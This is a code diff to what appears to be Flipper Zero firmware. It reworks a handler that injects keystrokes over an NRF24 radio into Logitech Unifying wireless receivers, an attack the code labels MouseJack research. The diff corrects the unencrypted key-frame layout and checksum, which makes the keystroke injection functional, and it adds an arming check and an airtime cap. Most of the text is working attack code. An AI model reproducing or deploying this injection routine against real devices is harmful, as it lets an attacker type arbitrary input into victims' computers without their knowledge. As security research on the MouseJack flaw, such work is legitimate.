@@ -12,18 +12,34 @@
 
 #define TAG "ProbeNRF24"
 
+// Logitech Unifying unencrypted keyboard frame (MouseJack research):
+// [0]=0x00 device idx, [1]=0xC1 frame type, [2]=modifiers, [3..8]=keycodes,
+// [9]=checksum = two's complement of the sum of bytes 0..8.
+#define NRF24_LOGITECH_KEY_FRAME_SIZE 10
+
+static void nrf24_build_key_frame(uint8_t* frame, uint8_t keycode) {
+    memset(frame, 0, NRF24_LOGITECH_KEY_FRAME_SIZE);
+    frame[0] = 0x00;
+    frame[1] = 0xC1;
+    frame[2] = 0x00;     // no modifiers
+    frame[3] = keycode;  // first key slot
+    uint8_t sum = 0;
+    for (int j = 0; j < NRF24_LOGITECH_KEY_FRAME_SIZE - 1; j++) {
+        sum += frame[j];
+    }
+    frame[NRF24_LOGITECH_KEY_FRAME_SIZE - 1] = (uint8_t)(0x100 - sum);
+}
+
 void handle_nrf24_inject_tx(FlockBridgeApp* app, const uint8_t* buffer, size_t length) {
+    // Authorisation gate: refuse before parsing unless armed on the Flipper
+    if (!flock_probe_check_armed(app)) return;
+
     notification_message(app->notifications, &sequence_blink_magenta_10);
     notification_message(app->notifications, &sequence_blink_magenta_10);
 
     FlockNrf24InjectPayload nrf_payload;
     if (!flock_protocol_parse_nrf24_inject(buffer, length, &nrf_payload)) {
-        size_t len = flock_protocol_create_error(
-            FLOCK_ERR_INVALID_PARAM, "Invalid NRF24 inject parameters",
-            app->tx_buffer, sizeof(app->tx_buffer));
-        if (len > 0) {
-            flock_bridge_send_data(app, app->tx_buffer, len);
-        }
+        flock_probe_send_error(app, FLOCK_ERR_INVALID_PARAM, "Invalid NRF24 inject parameters");
         return;
     }
 
@@ -33,40 +49,24 @@ void handle_nrf24_inject_tx(FlockBridgeApp* app, const uint8_t* buffer, size_t l
 
     // Validate parameters
     if (nrf_payload.keystroke_len == 0 || nrf_payload.keystroke_len > 64) {
-        size_t len = flock_protocol_create_error(
-            FLOCK_ERR_INVALID_PARAM, "NRF24 keystroke count invalid",
-            app->tx_buffer, sizeof(app->tx_buffer));
-        if (len > 0) {
-            flock_bridge_send_data(app, app->tx_buffer, len);
-        }
+        flock_probe_send_error(app, FLOCK_ERR_INVALID_PARAM, "NRF24 keystroke count invalid");
         return;
     }
 
     // Check if external radio module is available
     if (!app->external_radio || !external_radio_is_connected(app->external_radio)) {
-        size_t len = flock_protocol_create_error(
-            FLOCK_ERR_HARDWARE_FAIL, "NRF24 module not connected",
-            app->tx_buffer, sizeof(app->tx_buffer));
-        if (len > 0) {
-            flock_bridge_send_data(app, app->tx_buffer, len);
-        }
+        flock_probe_send_error(app, FLOCK_ERR_HARDWARE_FAIL, "NRF24 module not connected");
         return;
     }
 
     // Check for NRF24 inject capability
     uint32_t caps = external_radio_get_capabilities(app->external_radio);
     if (!(caps & EXT_RADIO_CAP_NRF24_INJECT)) {
-        size_t len = flock_protocol_create_error(
-            FLOCK_ERR_HARDWARE_FAIL, "NRF24 not supported by radio",
-            app->tx_buffer, sizeof(app->tx_buffer));
-        if (len > 0) {
-            flock_bridge_send_data(app, app->tx_buffer, len);
-        }
+        flock_probe_send_error(app, FLOCK_ERR_HARDWARE_FAIL, "NRF24 not supported by radio");
         return;
     }
 
     const uint8_t NRF24_CHANNEL = 5;
-    const uint8_t NRF24_PAYLOAD_SIZE = 22;
     const uint32_t KEYSTROKE_DELAY_MS = 50;
 
     FURI_LOG_I(TAG, "NRF24: configuring for channel %u", NRF24_CHANNEL);
@@ -76,65 +76,45 @@ void handle_nrf24_inject_tx(FlockBridgeApp* app, const uint8_t* buffer, size_t l
     config_cmd[0] = NRF24_CHANNEL;
     memcpy(&config_cmd[1], nrf_payload.address, 5);
 
-    if (!external_radio_send_command(app->external_radio, ExtRadioCmdNrf24Config, config_cmd, 6)) {
+    if (!flock_probe_ext_command(app, ExtRadioCmdNrf24Config, config_cmd, 6,
+            FLOCK_PROBE_EXT_ACK_TIMEOUT_MS)) {
         FURI_LOG_E(TAG, "NRF24: failed to configure");
-        size_t len = flock_protocol_create_error(
-            FLOCK_ERR_HARDWARE_FAIL, "Failed to configure NRF24",
-            app->tx_buffer, sizeof(app->tx_buffer));
-        if (len > 0) {
-            flock_bridge_send_data(app, app->tx_buffer, len);
-        }
         return;
     }
 
-    // Send each keystroke
+    uint32_t start_tick = furi_get_tick();
+
+    // Send each keystroke (key down, then key up)
     for (uint8_t i = 0; i < nrf_payload.keystroke_len; i++) {
+        if ((furi_get_tick() - start_tick) > furi_ms_to_ticks(FLOCK_PROBE_MAX_AIRTIME_MS)) {
+            FURI_LOG_W(TAG, "NRF24: airtime cap reached after %u keystrokes", i);
+            flock_probe_send_error(app, FLOCK_ERR_TIMEOUT, "NRF24 inject exceeded max airtime");
+            return;
+        }
+
         uint8_t keystroke = nrf_payload.keystrokes[i];
+        uint8_t payload[NRF24_LOGITECH_KEY_FRAME_SIZE];
 
-        // Build HID payload
-        uint8_t payload[NRF24_PAYLOAD_SIZE];
-        memset(payload, 0, sizeof(payload));
-
-        payload[0] = 0x00;  // Device type (keyboard)
-        payload[1] = 0xC1;  // Packet type
-        payload[2] = 0x00;  // Modifiers
-        payload[3] = 0x00;  // Reserved
-        payload[4] = 0x00;  // Reserved
-        payload[5] = 0x00;  // Reserved
-        payload[6] = keystroke;  // HID keycode
-        payload[7] = 0x00;  // Additional keys
-
-        // Calculate checksum
-        uint8_t checksum = 0;
-        for (int j = 0; j < NRF24_PAYLOAD_SIZE - 1; j++) {
-            checksum ^= payload[j];
+        // Key down. The radio replies TX-done or NACK per frame.
+        nrf24_build_key_frame(payload, keystroke);
+        if (!flock_probe_ext_command(app, ExtRadioCmdNrf24Tx, payload, sizeof(payload),
+                FLOCK_PROBE_EXT_ACK_TIMEOUT_MS)) {
+            FURI_LOG_W(TAG, "NRF24: key 0x%02X not transmitted", keystroke);
+            return;
         }
-        payload[NRF24_PAYLOAD_SIZE - 1] = checksum;
-
-        // Send key down
-        if (!external_radio_send_command(app->external_radio, ExtRadioCmdNrf24Tx, payload, NRF24_PAYLOAD_SIZE)) {
-            FURI_LOG_W(TAG, "NRF24: failed to send key 0x%02X", keystroke);
-        }
-
         FURI_LOG_D(TAG, "NRF24: sent key 0x%02X", keystroke);
         furi_delay_ms(10);
 
-        // Send key up
-        payload[6] = 0x00;
-        checksum = 0;
-        for (int j = 0; j < NRF24_PAYLOAD_SIZE - 1; j++) {
-            checksum ^= payload[j];
+        // Key up (all keys released)
+        nrf24_build_key_frame(payload, 0x00);
+        if (!flock_probe_ext_command(app, ExtRadioCmdNrf24Tx, payload, sizeof(payload),
+                FLOCK_PROBE_EXT_ACK_TIMEOUT_MS)) {
+            FURI_LOG_W(TAG, "NRF24: key-up after 0x%02X not transmitted", keystroke);
+            return;
         }
-        payload[NRF24_PAYLOAD_SIZE - 1] = checksum;
-
-        external_radio_send_command(app->external_radio, ExtRadioCmdNrf24Tx, payload, NRF24_PAYLOAD_SIZE);
         furi_delay_ms(KEYSTROKE_DELAY_MS);
     }
 
     FURI_LOG_I(TAG, "NRF24 Inject TX complete: %u keystrokes sent", nrf_payload.keystroke_len);
-
-    size_t len = flock_protocol_create_heartbeat(app->tx_buffer, sizeof(app->tx_buffer));
-    if (len > 0) {
-        flock_bridge_send_data(app, app->tx_buffer, len);
-    }
+    flock_probe_send_ok(app);
 }
